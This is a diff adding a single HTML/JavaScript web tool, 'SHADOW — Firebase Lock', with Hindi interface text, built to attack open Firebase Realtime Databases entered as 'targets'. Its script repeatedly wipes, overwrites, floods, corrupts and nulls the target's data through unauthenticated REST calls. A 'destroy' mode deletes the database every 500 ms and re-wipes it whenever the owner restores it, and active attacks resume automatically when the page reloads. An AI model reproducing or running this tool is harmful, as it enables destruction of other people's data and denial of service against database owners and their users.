@@ -1,0 +1,1031 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SHADOW — Firebase Lock</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  :root {
+    --bg: #0a0e1a;
+    --panel: #121829;
+    --panel-2: #1a2238;
+    --border: #2a3450;
+    --text: #e4e9f7;
+    --muted: #8b96b8;
+    --accent: #ff2d55;
+    --accent-2: #00d4ff;
+    --success: #00e676;
+    --warning: #ffab00;
+    --danger: #ff1744;
+  }
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', system-ui, sans-serif;
+    background: var(--bg);
+    color: var(--text);
+    min-height: 100vh;
+    padding: 20px;
+    background-image:
+      radial-gradient(circle at 20% 0%, rgba(255, 45, 85, 0.08) 0%, transparent 50%),
+      radial-gradient(circle at 80% 100%, rgba(0, 212, 255, 0.08) 0%, transparent 50%);
+  }
+  .container { max-width: 1200px; margin: 0 auto; }
+
+  /* Header */
+  header {
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    margin-bottom: 24px;
+    padding: 20px 24px;
+    background: var(--panel);
+    border: 1px solid var(--border);
+    border-radius: 16px;
+  }
+  .logo {
+    font-size: 24px;
+    font-weight: 800;
+    background: linear-gradient(135deg, var(--accent), var(--accent-2));
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    background-clip: text;
+  }
+  .status-badge {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    padding: 8px 16px;
+    background: var(--panel-2);
+    border: 1px solid var(--border);
+    border-radius: 999px;
+    font-size: 13px;
+    font-weight: 600;
+  }
+  .dot {
+    width: 8px; height: 8px; border-radius: 50%;
+    background: var(--muted);
+  }
+  .dot.online { background: var(--success); box-shadow: 0 0 12px var(--success); animation: pulse 2s infinite; }
+  .dot.offline { background: var(--danger); }
+  @keyframes pulse {
+    0%, 100% { opacity: 1; }
+    50% { opacity: 0.5; }
+  }
+
+  /* Grid */
+  .grid { display: grid; gap: 20px; }
+  .grid-2 { grid-template-columns: 1fr 1fr; }
+  .grid-3 { grid-template-columns: repeat(3, 1fr); }
+  @media (max-width: 900px) { .grid-2, .grid-3 { grid-template-columns: 1fr; } }
+
+  /* Panel */
+  .panel {
+    background: var(--panel);
+    border: 1px solid var(--border);
+    border-radius: 16px;
+    padding: 24px;
+  }
+  .panel h2 {
+    font-size: 16px;
+    font-weight: 700;
+    margin-bottom: 16px;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    color: var(--text);
+  }
+  .panel h2 .icon { font-size: 20px; }
+
+  /* Form */
+  .form-group { margin-bottom: 16px; }
+  .form-group label {
+    display: block;
+    font-size: 12px;
+    font-weight: 600;
+    color: var(--muted);
+    margin-bottom: 6px;
+    text-transform: uppercase;
+    letter-spacing: 0.5px;
+  }
+  .form-group input, .form-group select {
+    width: 100%;
+    padding: 12px 16px;
+    background: var(--panel-2);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    color: var(--text);
+    font-size: 14px;
+    font-family: inherit;
+    transition: border-color 0.2s;
+  }
+  .form-group input:focus, .form-group select:focus {
+    outline: none;
+    border-color: var(--accent-2);
+  }
+  .form-group input::placeholder { color: var(--muted); }
+
+  /* Buttons */
+  .btn-row { display: flex; gap: 10px; flex-wrap: wrap; margin-top: 16px; }
+  .btn {
+    flex: 1;
+    min-width: 120px;
+    padding: 12px 20px;
+    border: none;
+    border-radius: 10px;
+    font-size: 14px;
+    font-weight: 700;
+    cursor: pointer;
+    transition: all 0.2s;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 8px;
+  }
+  .btn:disabled { opacity: 0.5; cursor: not-allowed; }
+  .btn-primary {
+    background: linear-gradient(135deg, var(--accent), #ff6b8a);
+    color: white;
+  }
+  .btn-primary:hover:not(:disabled) { transform: translateY(-2px); box-shadow: 0 8px 24px rgba(255, 45, 85, 0.4); }
+  .btn-secondary {
+    background: var(--panel-2);
+    color: var(--text);
+    border: 1px solid var(--border);
+  }
+  .btn-secondary:hover:not(:disabled) { background: var(--border); }
+  .btn-danger {
+    background: linear-gradient(135deg, var(--danger), #ff5252);
+    color: white;
+  }
+  .btn-danger:hover:not(:disabled) { transform: translateY(-2px); box-shadow: 0 8px 24px rgba(255, 23, 68, 0.4); }
+  .btn-warning {
+    background: linear-gradient(135deg, var(--warning), #ffc400);
+    color: #0a0e1a;
+  }
+  .btn-warning:hover:not(:disabled) { transform: translateY(-2px); box-shadow: 0 8px 24px rgba(255, 171, 0, 0.4); }
+
+  /* Stats cards */
+  .stats { display: grid; grid-template-columns: repeat(4, 1fr); gap: 12px; margin-bottom: 20px; }
+  @media (max-width: 900px) { .stats { grid-template-columns: repeat(2, 1fr); } }
+  .stat-card {
+    background: var(--panel-2);
+    border: 1px solid var(--border);
+    border-radius: 12px;
+    padding: 16px;
+  }
+  .stat-card .label {
+    font-size: 11px;
+    color: var(--muted);
+    text-transform: uppercase;
+    letter-spacing: 0.5px;
+    margin-bottom: 6px;
+  }
+  .stat-card .value {
+    font-size: 24px;
+    font-weight: 800;
+    color: var(--text);
+  }
+  .stat-card .value.danger { color: var(--accent); }
+  .stat-card .value.success { color: var(--success); }
+  .stat-card .value.warning { color: var(--warning); }
+
+  /* Target list */
+  .targets { display: flex; flex-direction: column; gap: 10px; max-height: 400px; overflow-y: auto; }
+  .target {
+    background: var(--panel-2);
+    border: 1px solid var(--border);
+    border-radius: 12px;
+    padding: 14px 16px;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    gap: 12px;
+    transition: border-color 0.2s;
+  }
+  .target:hover { border-color: var(--accent-2); }
+  .target.active { border-color: var(--accent); background: rgba(255, 45, 85, 0.05); }
+  .target-info { flex: 1; min-width: 0; }
+  .target-id {
+    font-weight: 700;
+    font-size: 14px;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    margin-bottom: 4px;
+  }
+  .target-url {
+    font-size: 12px;
+    color: var(--muted);
+    overflow: hidden;
+    text-overflow: ellipsis;
+    white-space: nowrap;
+  }
+  .badge {
+    display: inline-flex;
+    align-items: center;
+    gap: 4px;
+    padding: 3px 8px;
+    border-radius: 6px;
+    font-size: 10px;
+    font-weight: 700;
+    text-transform: uppercase;
+    letter-spacing: 0.3px;
+  }
+  .badge-active { background: rgba(255, 45, 85, 0.15); color: var(--accent); }
+  .badge-stop { background: rgba(139, 150, 184, 0.15); color: var(--muted); }
+  .badge-limit { background: rgba(255, 171, 0, 0.15); color: var(--warning); }
+  .badge-ok { background: rgba(0, 230, 118, 0.15); color: var(--success); }
+  .badge-destroy { background: rgba(255, 23, 68, 0.2); color: var(--danger); }
+  .badge-hardcore { background: rgba(255, 107, 138, 0.2); color: #ff6b8a; }
+  .badge-normal { background: rgba(0, 212, 255, 0.15); color: var(--accent-2); }
+
+  .target-actions { display: flex; gap: 6px; }
+  .icon-btn {
+    width: 32px;
+    height: 32px;
+    border: none;
+    border-radius: 8px;
+    background: var(--panel);
+    color: var(--muted);
+    cursor: pointer;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 16px;
+    transition: all 0.2s;
+  }
+  .icon-btn:hover { background: var(--border); color: var(--text); }
+  .icon-btn.danger:hover { background: var(--danger); color: white; }
+
+  /* Log */
+  .log-container {
+    background: #050810;
+    border: 1px solid var(--border);
+    border-radius: 12px;
+    padding: 16px;
+    height: 300px;
+    overflow-y: auto;
+    font-family: 'Courier New', monospace;
+    font-size: 12px;
+    line-height: 1.6;
+  }
+  .log-line { padding: 3px 0; display: flex; gap: 8px; }
+  .log-line .time { color: var(--muted); flex-shrink: 0; }
+  .log-line .msg { word-break: break-word; }
+  .log-line.info .msg { color: var(--accent-2); }
+  .log-line.success .msg { color: var(--success); }
+  .log-line.warning .msg { color: var(--warning); }
+  .log-line.error .msg { color: var(--accent); }
+
+  /* Empty */
+  .empty {
+    text-align: center;
+    padding: 40px 20px;
+    color: var(--muted);
+    font-size: 14px;
+  }
+
+  /* Toast */
+  .toast-container {
+    position: fixed;
+    top: 20px;
+    right: 20px;
+    display: flex;
+    flex-direction: column;
+    gap: 10px;
+    z-index: 9999;
+    pointer-events: none;
+  }
+  .toast {
+    padding: 14px 20px;
+    border-radius: 12px;
+    background: var(--panel);
+    border: 1px solid var(--border);
+    color: var(--text);
+    font-size: 14px;
+    font-weight: 600;
+    box-shadow: 0 8px 32px rgba(0,0,0,0.5);
+    animation: slideIn 0.3s ease-out;
+    pointer-events: auto;
+    max-width: 360px;
+  }
+  .toast.success { border-color: var(--success); }
+  .toast.error { border-color: var(--accent); }
+  .toast.warning { border-color: var(--warning); }
+  @keyframes slideIn {
+    from { transform: translateX(100%); opacity: 0; }
+    to { transform: translateX(0); opacity: 1; }
+  }
+
+  /* Modal */
+  .modal-overlay {
+    position: fixed;
+    inset: 0;
+    background: rgba(0,0,0,0.7);
+    backdrop-filter: blur(4px);
+    display: none;
+    align-items: center;
+    justify-content: center;
+    z-index: 9998;
+    padding: 20px;
+  }
+  .modal-overlay.show { display: flex; }
+  .modal {
+    background: var(--panel);
+    border: 1px solid var(--border);
+    border-radius: 20px;
+    padding: 32px;
+    max-width: 480px;
+    width: 100%;
+  }
+  .modal h3 { font-size: 20px; font-weight: 800; margin-bottom: 12px; }
+  .modal p { color: var(--muted); font-size: 14px; line-height: 1.6; margin-bottom: 24px; }
+  .modal .btn-row { margin-top: 0; }
+
+  /* Tabs */
+  .tabs {
+    display: flex;
+    gap: 4px;
+    margin-bottom: 20px;
+    background: var(--panel-2);
+    padding: 4px;
+    border-radius: 12px;
+    border: 1px solid var(--border);
+  }
+  .tab {
+    flex: 1;
+    padding: 10px 16px;
+    border: none;
+    background: transparent;
+    color: var(--muted);
+    font-size: 13px;
+    font-weight: 700;
+    cursor: pointer;
+    border-radius: 8px;
+    transition: all 0.2s;
+  }
+  .tab.active {
+    background: var(--panel);
+    color: var(--text);
+    box-shadow: 0 2px 8px rgba(0,0,0,0.3);
+  }
+
+  .footer {
+    text-align: center;
+    color: var(--muted);
+    font-size: 12px;
+    margin-top: 32px;
+    padding: 20px;
+  }
+</style>
+</head>
+<body>
+
+<div class="container">
+
+  <!-- Header -->
+  <header>
+    <div class="logo">SHADOW — Firebase Lock</div>
+    <div class="status-badge">
+      <span class="dot" id="statusDot"></span>
+      <span id="statusText">Connecting...</span>
+    </div>
+  </header>
+
+  <!-- Stats -->
+  <div class="stats">
+    <div class="stat-card">
+      <div class="label">Total Targets</div>
+      <div class="value" id="statTargets">0</div>
+    </div>
+    <div class="stat-card">
+      <div class="label">Active Chaos</div>
+      <div class="value danger" id="statActive">0</div>
+    </div>
+    <div class="stat-card">
+      <div class="label">Total Actions</div>
+      <div class="value" id="statActions">0</div>
+    </div>
+    <div class="stat-card">
+      <div class="label">Restore Attempts</div>
+      <div class="value warning" id="statRestores">0</div>
+    </div>
+  </div>
+
+  <!-- Main Grid -->
+  <div class="grid grid-2">
+
+    <!-- Left: Add target -->
+    <div class="panel">
+      <h2><span class="icon">🎯</span> New Target</h2>
+
+      <div class="form-group">
+        <label>Firebase URL</label>
+        <input type="text" id="inputUrl" placeholder="https://myapp.firebaseio.com" />
+      </div>
+
+      <div class="form-group">
+        <label>Target ID (unique name)</label>
+        <input type="text" id="inputId" placeholder="my-db-1" />
+      </div>
+
+      <div class="form-group">
+        <label>Mode</label>
+        <select id="inputMode">
+          <option value="normal">💀 Normal Lock</option>
+          <option value="hardcore">🔥 Hardcore Lock</option>
+          <option value="destroy">🔒 Destroy (anti-restore)</option>
+        </select>
+      </div>
+
+      <div class="btn-row">
+        <button class="btn btn-primary" onclick="addTarget()">
+          🚀 Start Lock
+        </button>
+      </div>
+    </div>
+
+    <!-- Right: Targets -->
+    <div class="panel">
+      <h2><span class="icon">📋</span> Targets</h2>
+      <div class="targets" id="targetsList">
+        <div class="empty">कोई target नहीं है। बायीं तरफ से जोड़ें।</div>
+      </div>
+    </div>
+
+  </div>
+
+  <!-- Log -->
+  <div class="panel" style="margin-top: 20px;">
+    <h2><span class="icon">📜</span> Live Log</h2>
+    <div class="log-container" id="logContainer">
+      <div class="log-line info">
+        <span class="time">--:--:--</span>
+        <span class="msg">SHADOW ready. Waiting for targets...</span>
+      </div>
+    </div>
+    <div class="btn-row" style="margin-top: 12px;">
+      <button class="btn btn-secondary" onclick="clearLog()">🗑️ Clear Log</button>
+      <button class="btn btn-secondary" onclick="exportData()">💾 Export Data</button>
+    </div>
+  </div>
+
+  <div class="footer">
+    SHADOW — Firebase Lock · Local-first · Built with 💀
+  </div>
+</div>
+
+<!-- Toast container -->
+<div class="toast-container" id="toastContainer"></div>
+
+<!-- Confirm Modal -->
+<div class="modal-overlay" id="modalOverlay">
+  <div class="modal">
+    <h3 id="modalTitle">Confirm</h3>
+    <p id="modalMessage"></p>
+    <div class="btn-row">
+      <button class="btn btn-secondary" onclick="closeModal(false)">Cancel</button>
+      <button class="btn btn-danger" id="modalConfirm" onclick="closeModal(true)">Confirm</button>
+    </div>
+  </div>
+</div>
+
+<script>
+// =====================================================================
+//  STATE
+// =====================================================================
+
+const state = {
+  targets: JSON.parse(localStorage.getItem('shadow_targets') || '{}'),
+  logs: [],
+  intervals: {},
+};
+
+let modalResolver = null;
+
+// =====================================================================
+//  UTILS
+// =====================================================================
+
+function saveState() {
+  localStorage.setItem('shadow_targets', JSON.stringify(state.targets));
+}
+
+function nowTime() {
+  return new Date().toTimeString().slice(0, 8);
+}
+
+function log(msg, level = 'info') {
+  const el = document.getElementById('logContainer');
+  const line = document.createElement('div');
+  line.className = `log-line ${level}`;
+  line.innerHTML = `<span class="time">${nowTime()}</span><span class="msg">${escapeHtml(msg)}</span>`;
+  el.appendChild(line);
+  el.scrollTop = el.scrollHeight;
+  while (el.children.length > 500) el.removeChild(el.firstChild);
+}
+
+function escapeHtml(s) {
+  const d = document.createElement('div');
+  d.textContent = s;
+  return d.innerHTML;
+}
+
+function toast(msg, type = 'success') {
+  const container = document.getElementById('toastContainer');
+  const t = document.createElement('div');
+  t.className = `toast ${type}`;
+  t.textContent = msg;
+  container.appendChild(t);
+  setTimeout(() => {
+    t.style.opacity = '0';
+    t.style.transition = 'opacity 0.3s';
+    setTimeout(() => t.remove(), 300);
+  }, 3000);
+}
+
+function confirmDialog(title, message) {
+  return new Promise((resolve) => {
+    document.getElementById('modalTitle').textContent = title;
+    document.getElementById('modalMessage').textContent = message;
+    document.getElementById('modalOverlay').classList.add('show');
+    modalResolver = resolve;
+  });
+}
+
+function closeModal(result) {
+  document.getElementById('modalOverlay').classList.remove('show');
+  if (modalResolver) {
+    modalResolver(result);
+    modalResolver = null;
+  }
+}
+
+// =====================================================================
+//  FIREBASE OPERATIONS
+// =====================================================================
+
+function normalizeUrl(raw) {
+  let url = raw.trim().replace(/\/+$/, '');
+  if (url.toLowerCase().endsWith('.json')) url = url.slice(0, -5);
+  if (!url.startsWith('http')) url = 'https://' + url;
+  if (!url.includes('.firebaseio.com') && !url.includes('firebasedatabase.app')) {
+    const host = url.replace('https://', '').replace('http://', '');
+    url = `https://${host}.firebaseio.com`;
+  }
+  return url;
+}
+
+async function fbDelete(url) {
+  try {
+    const r = await fetch(`${url}/.json`, { method: 'DELETE' });
+    return r.status === 200 || r.status === 204;
+  } catch { return false; }
+}
+
+async function fbFetch(url) {
+  try {
+    const r = await fetch(`${url}/.json`);
+    if (r.status === 200 || r.status === 204) {
+      try { return await r.json() || {}; } catch { return {}; }
+    }
+    return null;
+  } catch { return null; }
+}
+
+async function fbPut(url, path, value) {
+  try {
+    const full = path ? `${url}/${path}.json` : `${url}/.json`;
+    const r = await fetch(full, {
+      method: 'PUT',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(value),
+    });
+    return r.status === 200 || r.status === 204;
+  } catch { return false; }
+}
+
+// =====================================================================
+//  RANDOM GENERATORS
+// =====================================================================
+
+function randKey(min = 4, max = 16) {
+  const len = Math.floor(Math.random() * (max - min + 1)) + min;
+  const chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789';
+  let s = '';
+  for (let i = 0; i < len; i++) s += chars[Math.floor(Math.random() * chars.length)];
+  return s;
+}
+
+function randValue(deep = false) {
+  const opts = [
+    () => Math.floor(Math.random() * 2000000000) - 1000000000,
+    () => Math.random() * 1000000,
+    () => randKey(8, 40),
+    () => true, () => false, () => null,
+    () => Array.from({ length: Math.floor(Math.random() * 13) + 3 }, () => Math.floor(Math.random() * 1000)),
+  ];
+  if (deep) {
+    opts.push(() => {
+      const o = {};
+      for (let i = 0; i < Math.floor(Math.random() * 6) + 2; i++) o[randKey()] = randValue();
+      return o;
+    });
+  }
+  return opts[Math.floor(Math.random() * opts.length)]();
+}
+
+function randomPath(depth = 5) {
+  const d = Math.floor(Math.random() * depth) + 1;
+  const parts = [];
+  for (let i = 0; i < d; i++) parts.push(randKey());
+  return parts.join('/');
+}
+
+function flattenPaths(obj, prefix = '') {
+  const out = [];
+  if (obj && typeof obj === 'object' && !Array.isArray(obj)) {
+    for (const [k, v] of Object.entries(obj)) {
+      const p = prefix ? `${prefix}/${k}` : k;
+      if (v && typeof v === 'object' && !Array.isArray(v) && Object.keys(v).length) {
+        out.push(...flattenPaths(v, p));
+      } else out.push(p);
+    }
+  }
+  return out;
+}
+
+function getPath(obj, p) {
+  let cur = obj;
+  for (const part of p.split('/').filter(Boolean)) {
+    if (!cur || typeof cur !== 'object') return null;
+    cur = cur[part];
+  }
+  return cur;
+}
+
+// =====================================================================
+//  LOCK ACTIONS
+// =====================================================================
+
+async function doAction(url, mode) {
+  const hardcore = mode === 'hardcore';
+  const actions = hardcore
+    ? ['overwrite_root', 'delete_root', 'deep_nuke', 'flood', 'null_bomb']
+    : ['add', 'delete_random', 'overwrite_root', 'delete_root', 'corrupt',
+       'flood', 'deep_nuke', 'swap_values', 'type_change', 'null_bomb',
+       'empty_string_bomb', 'duplicate_bomb'];
+  const action = actions[Math.floor(Math.random() * actions.length)];
+
+  try {
+    if (action === 'add') {
+      const p = randomPath();
+      await fbPut(url, p, randValue(true));
+      return `ADD /${p}`;
+    }
+    if (action === 'delete_random') {
+      const data = await fbFetch(url);
+      const paths = flattenPaths(data);
+      if (!paths.length) return 'DEL (empty)';
+      const n = Math.min(paths.length, Math.floor(Math.random() * 11) + 5);
+      for (let i = 0; i < n; i++) {
+        const p = paths.splice(Math.floor(Math.random() * paths.length), 1)[0];
+        await fbDelete(`${url}/${p}`);
+      }
+      return `DEL ${n}`;
+    }
+    if (action === 'overwrite_root') {
+      const g = {};
+      const n = Math.floor(Math.random() * 21) + 5;
+      for (let i = 0; i < n; i++) g[randKey()] = randValue(true);
+      await fbPut(url, '', g);
+      return `OVERWRITE (${n})`;
+    }
+    if (action === 'delete_root') {
+      await fbDelete(url);
+      return '💥 WIPE /';
+    }
+    if (action === 'corrupt') {
+      const data = await fbFetch(url);
+      const paths = flattenPaths(data);
+      if (!paths.length) return 'MUTATE (empty)';
+      const n = Math.min(paths.length, Math.floor(Math.random() * 16) + 5);
+      for (let i = 0; i < n; i++) {
+        const p = paths[Math.floor(Math.random() * paths.length)];
+        await fbPut(url, p, randValue(true));
+      }
+      return `MUTATE ${n}`;
+    }
+    if (action === 'flood') {
+      const n = 200;
+      const promises = [];
+      for (let i = 0; i < n; i++) promises.push(fbPut(url, randKey(), randValue(true)));
+      await Promise.all(promises);
+      return `FLOOD ${n}`;
+    }
+    if (action === 'deep_nuke') {
+      const data = await fbFetch(url);
+      const paths = flattenPaths(data);
+      if (!paths.length) return 'NUKE (empty)';
+      const n = Math.min(paths.length, Math.floor(Math.random() * 41) + 20);
+      await Promise.all(paths.slice(0, n).map(p => fbDelete(`${url}/${p}`)));
+      return `NUKE ${n}`;
+    }
+    if (action === 'swap_values') {
+      const data = await fbFetch(url);
+      const paths = flattenPaths(data);
+      if (paths.length < 2) return 'SWAP (need 2+)';
+      const i = Math.floor(Math.random() * paths.length);
+      let j = Math.floor(Math.random() * (paths.length - 1));
+      if (j >= i) j++;
+      const [a, b] = [paths[i], paths[j]];
+      const va = getPath(data, a);
+      const vb = getPath(data, b);
+      await fbPut(url, a, vb);
+      await fbPut(url, b, va);
+      return `SWAP /${a} ↔ /${b}`;
+    }
+    if (action === 'type_change') {
+      const data = await fbFetch(url);
+      const paths = flattenPaths(data);
+      if (!paths.length) return 'TYPE (empty)';
+      const p = paths[Math.floor(Math.random() * paths.length)];
+      const opts = [42, 'shadow', true, null, [], {}, -1, 3.14];
+      await fbPut(url, p, opts[Math.floor(Math.random() * opts.length)]);
+      return `TYPE /${p}`;
+    }
+    if (action === 'null_bomb') {
+      const data = await fbFetch(url);
+      const paths = flattenPaths(data);
+      if (!paths.length) return 'NULL (empty)';
+      const n = Math.min(paths.length, Math.floor(Math.random() * 26) + 15);
+      await Promise.all(paths.slice(0, n).map(p => fbPut(url, p, null)));
+      return `NULL ${n}`;
+    }
+    if (action === 'empty_string_bomb') {
+      const data = await fbFetch(url);
+      const paths = flattenPaths(data);
+      if (!paths.length) return 'EMPTY (empty)';
+      const n = Math.min(paths.length, Math.floor(Math.random() * 21) + 10);
+      await Promise.all(paths.slice(0, n).map(p => fbPut(url, p, '')));
+      return `EMPTY ${n}`;
+    }
+    if (action === 'duplicate_bomb') {
+      const data = await fbFetch(url);
+      const paths = flattenPaths(data);
+      if (!paths.length) return 'DUP (empty)';
+      const n = Math.min(paths.length, Math.floor(Math.random() * 16) + 5);
+      for (let i = 0; i < n; i++) {
+        const p = paths[Math.floor(Math.random() * paths.length)];
+        await fbPut(url, randKey(), { [randKey()]: getPath(data, p) });
+      }
+      return `DUP ${n}`;
+    }
+    return 'NOP';
+  } catch (e) {
+    return `ERR (${e.message.slice(0, 60)})`;
+  }
+}
+
+// =====================================================================
+//  DESTROY / ANTI-RESTORE
+// =====================================================================
+
+async function destroyCycle(url, id) {
+  const t = state.targets[id];
+  if (!t || !t.active) return;
+
+  await fbDelete(url);
+  await new Promise(r => setTimeout(r, 300));
+  const data = await fbFetch(url);
+
+  if (data && (Array.isArray(data) ? data.length : Object.keys(data).length) > 0) {
+    const keys = Array.isArray(data) ? data.length : Object.keys(data).length;
+    await fbDelete(url);
+    t.restores = (t.restores || 0) + 1;
+    saveState();
+    log(`🚨 [${id}] RESTORE DETECTED! ${keys} keys came back → re-wiped`, 'error');
+    toast(`🚨 ${id}: restore attempt #${t.restores}`, 'error');
+    updateStats();
+  }
+  t.count = (t.count || 0) + 1;
+  saveState();
+}
+
+// =====================================================================
+//  TARGET MANAGEMENT
+// =====================================================================
+
+async function addTarget() {
+  const url = normalizeUrl(document.getElementById('inputUrl').value);
+  const id = document.getElementById('inputId').value.trim();
+  const mode = document.getElementById('inputMode').value;
+
+  if (!id) return toast('ID दें', 'error');
+
+  for (const [tid, t] of Object.entries(state.targets)) {
+    if (t.url === url && tid !== id) {
+      return toast(`यह URL पहले से \"${tid}\" के रूप में है`, 'error');
+    }
+  }
+
+  if (mode === 'destroy') {
+    const ok = await confirmDialog(
+      '🔒 Destroy Mode',
+      `\"${id}\" का पूरा DB delete होगा, और कोई restore करे तो फिर delete होगा। पक्का?`
+    );
+    if (!ok) return;
+  }
+
+  log(`Connecting to ${url}...`, 'info');
+  const test = await fbFetch(url);
+  if (test === null) {
+    log(`❌ Connection failed to ${url}`, 'error');
+    return toast('Connection fail — DB reachable है या नहीं देखें', 'error');
+  }
+
+  state.targets[id] = {
+    url, mode, active: true,
+    count: 0, restores: 0,
+    started: Date.now(),
+  };
+  saveState();
+  log(`✅ [${id}] ${mode.toUpperCase()} started`, 'success');
+  toast(`✅ ${id} started (${mode})`, 'success');
+
+  document.getElementById('inputUrl').value = '';
+  document.getElementById('inputId').value = '';
+
+  startLoop(id);
+  renderTargets();
+  updateStats();
+}
+
+function startLoop(id) {
+  if (state.intervals[id]) clearInterval(state.intervals[id]);
+  const t = state.targets[id];
+  if (!t) return;
+
+  if (t.mode === 'destroy') {
+    state.intervals[id] = setInterval(() => destroyCycle(t.url, id), 500);
+  } else {
+    const interval = t.mode === 'hardcore' ? 150 : 300;
+    const perTick = t.mode === 'hardcore' ? 10 : 6;
+    state.intervals[id] = setInterval(async () => {
+      const promises = [];
+      for (let i = 0; i < perTick; i++) {
+        promises.push(doAction(t.url, t.mode).then(r => {
+          t.count = (t.count || 0) + 1;
+          if (Math.random() < 0.1) log(`[${id}] ${r}`, 'info');
+        }));
+      }
+      await Promise.all(promises);
+      saveState();
+      updateStats();
+    }, interval);
+  }
+}
+
+function stopTarget(id) {
+  if (state.intervals[id]) clearInterval(state.intervals[id]);
+  delete state.intervals[id];
+  if (state.targets[id]) state.targets[id].active = false;
+  saveState();
+  log(`🛑 [${id}] stopped`, 'warning');
+  toast(`${id} stopped`, 'warning');
+  renderTargets();
+  updateStats();
+}
+
+async function removeTarget(id) {
+  const ok = await confirmDialog('Remove', `\"${id}\" हटा दें?`);
+  if (!ok) return;
+  stopTarget(id);
+  delete state.targets[id];
+  saveState();
+  log(`🗑️ [${id}] removed`, 'warning');
+  renderTargets();
+  updateStats();
+}
+
+// =====================================================================
+//  RENDER
+// =====================================================================
+
+function renderTargets() {
+  const list = document.getElementById('targetsList');
+  const entries = Object.entries(state.targets);
+
+  if (!entries.length) {
+    list.innerHTML = '<div class="empty">कोई target नहीं है। बायीं तरफ से जोड़ें।</div>';
+    return;
+  }
+
+  list.innerHTML = entries.map(([id, t]) => {
+    const active = t.active;
+    const modeBadge = t.mode === 'destroy'
+      ? '<span class="badge badge-destroy">🔒 Destroy</span>'
+      : t.mode === 'hardcore'
+        ? '<span class="badge badge-hardcore">🔥 Hardcore</span>'
+        : '<span class="badge badge-normal">💀 Normal</span>';
+
+    return `
+      <div class="target ${active ? 'active' : ''}">
+        <div class="target-info">
+          <div class="target-id">
+            ${active ? '<span class="dot online" style="width:6px;height:6px"></span>' : '<span class="dot offline" style="width:6px;height:6px"></span>'}
+            ${escapeHtml(id)}
+            ${modeBadge}
+          </div>
+          <div class="target-url">${escapeHtml(t.url)}</div>
+          <div style="font-size:11px;color:var(--muted);margin-top:6px">
+            ⚡ ${t.count || 0} actions ${t.restores ? `· 🚨 ${t.restores} restores` : ''}
+          </div>
+        </div>
+        <div class="target-actions">
+          ${active
+            ? `<button class="icon-btn" onclick="stopTarget('${escapeHtml(id)}')\" title=\"Stop\">🛑</button>`
+            : `<button class="icon-btn" onclick=\"resumeTarget('${escapeHtml(id)}')\" title=\"Resume\">▶️</button>`}\n          <button class="icon-btn danger" onclick=\"removeTarget('${escapeHtml(id)}')\" title=\"Remove\">🗑️</button>\n        </div>
+      </div>
+    `;
+  }).join('');
+}
+
+function resumeTarget(id) {
+  const t = state.targets[id];
+  if (!t) return;
+  t.active = true;
+  saveState();
+  startLoop(id);
+  log(`▶️ [${id}] resumed`, 'success');
+  renderTargets();
+  updateStats();
+}
+
+function updateStats() {
+  const targets = Object.values(state.targets);
+  const activeCount = targets.filter(t => t.active).length;
+  const totalActions = targets.reduce((s, t) => s + (t.count || 0), 0);
+  const totalRestores = targets.reduce((s, t) => s + (t.restores || 0), 0);
+
+  document.getElementById('statTargets').textContent = targets.length;
+  document.getElementById('statActive').textContent = activeCount;
+  document.getElementById('statActions').textContent = totalActions.toLocaleString();
+  document.getElementById('statRestores').textContent = totalRestores;
+
+  const dot = document.getElementById('statusDot');
+  const text = document.getElementById('statusText');
+  if (activeCount > 0) {
+    dot.className = 'dot online';
+    text.textContent = `${activeCount} active`;
+  } else {
+    dot.className = 'dot offline';
+    text.textContent = 'Idle';
+  }
+}
+
+function clearLog() {
+  document.getElementById('logContainer').innerHTML =
+    '<div class="log-line info"><span class="time">--:--:--</span><span class="msg">Log cleared.</span></div>';
+}
+
+function exportData() {
+  const data = {
+    exported_at: new Date().toISOString(),
+    targets: state.targets,
+  };
+  const blob = new Blob([JSON.stringify(data, null, 2)], { type: 'application/json' });
+  const url = URL.createObjectURL(blob);
+  const a = document.createElement('a');
+  a.href = url;
+  a.download = `shadow-export-${Date.now()}.json`;
+  a.click();
+  URL.revokeObjectURL(url);
+  toast('Export downloaded', 'success');
+}
+
+// =====================================================================
+//  INIT
+// =====================================================================
+
+function init() {
+  renderTargets();
+  updateStats();
+  // Resume active targets
+  for (const [id, t] of Object.entries(state.targets)) {
+    if (t.active) {
+      log(`▶️ Resuming [${id}]...`, 'info');
+      startLoop(id);
+    }
+  }
+  log(`Loaded ${Object.keys(state.targets).length} targets from storage`, 'success');
+}
+
+document.getElementById('modalOverlay').addEventListener('click', (e) => {
+  if (e.target.id === 'modalOverlay') closeModal(false);
+});
+
+init();
+</script>
+</body>
+</html>
